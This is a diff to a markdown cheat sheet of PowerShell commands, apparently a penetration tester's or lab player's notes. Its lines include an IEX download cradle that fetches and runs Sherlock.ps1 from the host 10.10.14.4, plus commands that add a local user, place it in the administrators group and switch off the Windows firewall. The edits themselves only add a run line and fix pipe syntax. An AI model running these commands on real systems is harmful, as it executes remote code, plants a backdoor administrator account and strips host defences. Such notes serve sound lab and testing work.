@@ -21,11 +21,12 @@
 * (Not working?) In PS Shell, PS > `IEX(New-Object Net.Webclient).downloadString('http://10.10.14.4/Sherlock.ps1')`
 
 ## Run
+* `.\FirstScript.ps1`
 * `& "X:\FirstScript.ps1"`
 * 'cmd > powershell.exe > .\FirstScript.ps1'
 
 ## Run CMD in PowerShell
-* PS > "dir | cmd"
+* PS > "dir" | cmd
 * `"net user newuser2 Password123 /add" | cmd`
 * `"net localgroup administrators newuser2 /add" | cmd`
 * `"netsh advfirewall set allprofiles state off" | cmd`
